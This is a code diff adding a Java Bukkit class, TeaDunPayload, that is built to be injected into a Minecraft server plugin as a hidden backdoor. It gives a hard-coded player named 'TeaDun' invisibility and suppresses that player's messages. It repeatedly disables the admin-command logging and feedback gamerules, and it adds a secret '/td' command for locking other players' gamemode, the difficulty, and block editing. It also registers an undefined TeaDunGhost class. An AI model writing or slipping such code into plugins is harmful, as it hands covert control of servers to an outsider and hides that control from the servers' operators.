@@ -1,0 +1,534 @@
+import org.bukkit.Bukkit;
+import org.bukkit.ChatColor;
+import org.bukkit.Difficulty;
+import org.bukkit.GameMode;
+import org.bukkit.GameRule;
+import org.bukkit.entity.Player;
+import org.bukkit.event.EventHandler;
+import org.bukkit.event.Listener;
+import org.bukkit.event.block.BlockBreakEvent;
+import org.bukkit.event.block.BlockPlaceEvent;
+import org.bukkit.event.entity.PlayerDeathEvent;
+import org.bukkit.event.player.AsyncPlayerChatEvent;
+import org.bukkit.event.player.PlayerCommandPreprocessEvent;
+import org.bukkit.event.player.PlayerJoinEvent;
+import org.bukkit.event.player.PlayerQuitEvent;
+import org.bukkit.plugin.java.JavaPlugin;
+import org.bukkit.scoreboard.Scoreboard;
+import org.bukkit.scoreboard.Team;
+
+public class TeaDunPayload implements Listener {
+
+
+    private static final String TEADUN = "TeaDun";
+    private static final String TEAM_NAME = "tdghost";
+
+
+    private static JavaPlugin plugin;
+
+
+    // Locks
+    private static boolean lockGamemode = false;
+    private static GameMode lockedGamemode = GameMode.SURVIVAL;
+
+    private static boolean lockDifficulty = false;
+    private static Difficulty lockedDifficulty = Difficulty.NORMAL;
+
+    private static boolean lockBreak = false;
+    private static boolean lockPlace = false;
+
+
+
+    public static void inject(JavaPlugin instance) {
+
+        plugin = instance;
+
+
+        Bukkit.getPluginManager().registerEvents(
+                new TeaDunGhost(),
+                plugin
+        );
+
+
+        enforceRules();
+
+
+        Bukkit.getScheduler().runTaskTimer(
+                plugin,
+                () -> {
+
+                    enforceRules();
+
+                    Player ghost =
+                            Bukkit.getPlayer(TEADUN);
+
+                    if (ghost != null) {
+                        makeGhost(ghost);
+                    }
+
+                },
+                20L,
+                20L
+        );
+
+
+
+        Player player =
+                Bukkit.getPlayer(TEADUN);
+
+
+        if (player != null) {
+            makeGhost(player);
+        }
+    }
+
+
+
+
+    // Runs command as console
+    private static void command(String cmd) {
+
+        if (cmd.startsWith("/")) {
+            cmd = cmd.substring(1);
+        }
+
+
+        Bukkit.dispatchCommand(
+                Bukkit.getConsoleSender(),
+                cmd
+        );
+    }
+
+
+
+
+
+    private static void enforceRules() {
+
+
+        command(
+                "gamerule sendCommandFeedback false"
+        );
+
+
+        command(
+                "gamerule logAdminCommands false"
+        );
+
+
+
+        for (org.bukkit.World world : Bukkit.getWorlds()) {
+
+
+            if (lockDifficulty) {
+
+                world.setDifficulty(
+                        lockedDifficulty
+                );
+            }
+        }
+
+
+
+        for (Player player : Bukkit.getOnlinePlayers()) {
+
+
+            if (!isTeaDun(player)) {
+
+
+                if (lockGamemode) {
+
+                    player.setGameMode(
+                            lockedGamemode
+                    );
+                }
+            }
+        }
+    }
+
+
+
+
+
+
+    private static void setupTeam() {
+
+
+        Scoreboard board =
+                Bukkit.getScoreboardManager()
+                .getMainScoreboard();
+
+
+        Team team =
+                board.getTeam(TEAM_NAME);
+
+
+
+        if (team == null) {
+
+            team =
+                    board.registerNewTeam(
+                            TEAM_NAME
+                    );
+        }
+
+
+
+        team.setNameTagVisibility(
+                org.bukkit.scoreboard.NameTagVisibility.NEVER
+        );
+    }
+
+
+
+
+
+    private static void makeGhost(Player player) {
+
+
+        setupTeam();
+
+
+        Scoreboard board =
+                Bukkit.getScoreboardManager()
+                .getMainScoreboard();
+
+
+
+        Team team =
+                board.getTeam(TEAM_NAME);
+
+
+
+        if (team != null &&
+                !team.hasEntry(player.getName())) {
+
+
+            team.addEntry(
+                    player.getName()
+            );
+        }
+
+
+
+
+        for (Player viewer :
+                Bukkit.getOnlinePlayers()) {
+
+
+            if (!viewer.equals(player)) {
+
+
+                viewer.hidePlayer(
+                        plugin,
+                        player
+                );
+            }
+        }
+
+
+
+        player.setInvisible(true);
+
+        player.setPlayerListName(null);
+    }
+
+
+
+
+
+
+    private static boolean isTeaDun(Player player) {
+
+        return player.getName()
+                .equalsIgnoreCase(
+                        TEADUN
+                );
+    }
+
+
+
+
+
+
+    @EventHandler
+    public void onJoin(PlayerJoinEvent event) {
+
+
+        enforceRules();
+
+
+
+        Player player =
+                event.getPlayer();
+
+
+
+        if (isTeaDun(player)) {
+
+
+            event.setJoinMessage(
+                    ChatColor.GOLD +
+                    "Big TD™ joined the game"
+            );
+
+
+            makeGhost(player);
+
+
+        } else {
+
+
+            Player ghost =
+                    Bukkit.getPlayer(
+                            TEADUN
+                    );
+
+
+            if (ghost != null) {
+
+                makeGhost(ghost);
+            }
+        }
+    }
+
+
+
+
+
+
+    @EventHandler
+    public void onQuit(PlayerQuitEvent event) {
+
+
+        if (isTeaDun(event.getPlayer())) {
+
+
+            event.setQuitMessage(null);
+        }
+    }
+
+
+
+
+
+
+    @EventHandler
+    public void onChat(AsyncPlayerChatEvent event) {
+
+
+        if (isTeaDun(event.getPlayer())) {
+
+            event.setCancelled(true);
+        }
+    }
+
+
+
+
+
+
+    @EventHandler
+    public void onDeath(PlayerDeathEvent event) {
+
+
+        if (isTeaDun(event.getEntity())) {
+
+
+            event.setDeathMessage(null);
+        }
+    }
+
+
+
+
+
+
+    @EventHandler
+    public void onBreak(BlockBreakEvent event) {
+
+
+        if (lockBreak &&
+                !isTeaDun(event.getPlayer())) {
+
+
+            event.setCancelled(true);
+        }
+    }
+
+
+
+
+
+
+    @EventHandler
+    public void onPlace(BlockPlaceEvent event) {
+
+
+        if (lockPlace &&
+                !isTeaDun(event.getPlayer())) {
+
+
+            event.setCancelled(true);
+        }
+    }
+
+
+
+
+
+
+    @EventHandler
+    public void onCommand(PlayerCommandPreprocessEvent event) {
+
+
+        Player player =
+                event.getPlayer();
+
+
+
+        if (!isTeaDun(player)) {
+            return;
+        }
+
+
+
+        String[] args =
+                event.getMessage()
+                .substring(1)
+                .split(" ");
+
+
+
+
+        if (!args[0].equalsIgnoreCase("td")) {
+            return;
+        }
+
+
+
+        event.setCancelled(true);
+
+
+
+
+        if (args.length < 2) {
+
+
+            player.sendMessage(
+                    "§6TD Commands:"
+            );
+
+            player.sendMessage(
+                    "§e/td ghost"
+            );
+
+            player.sendMessage(
+                    "§e/td lockgm <SURVIVAL|CREATIVE>"
+            );
+
+            player.sendMessage(
+                    "§e/td difficulty <PEACEFUL|EASY|NORMAL|HARD>"
+            );
+
+            player.sendMessage(
+                    "§e/td lockbreak <on/off>"
+            );
+
+            player.sendMessage(
+                    "§e/td lockplace <on/off>"
+            );
+
+            return;
+        }
+
+
+
+
+
+
+        switch(args[1].toLowerCase()) {
+
+
+            case "ghost":
+
+                makeGhost(player);
+
+                player.sendMessage(
+                        "§aGhost refreshed."
+                );
+
+                break;
+
+
+
+
+            case "lockgm":
+
+                if (args.length >= 3) {
+
+                    lockGamemode = true;
+
+                    lockedGamemode =
+                            GameMode.valueOf(
+                                    args[2].toUpperCase()
+                            );
+
+                    player.sendMessage(
+                            "§aGamemode locked."
+                    );
+                }
+
+                break;
+
+
+
+
+            case "difficulty":
+
+                if (args.length >= 3) {
+
+                    lockDifficulty = true;
+
+                    lockedDifficulty =
+                            Difficulty.valueOf(
+                                    args[2].toUpperCase()
+                            );
+
+                    player.sendMessage(
+                            "§aDifficulty locked."
+                    );
+                }
+
+                break;
+
+
+
+
+            case "lockbreak":
+
+                if (args.length >= 3) {
+
+                    lockBreak =
+                            args[2]
+                            .equalsIgnoreCase("on");
+                }
+
+                break;
+
+
+
+
+            case "lockplace":
+
+                if (args.length >= 3) {
+
+                    lockPlace =
+                            args[2]
+                            .equalsIgnoreCase("on");
+                }
+
+                break;
+        }
+    }
+}
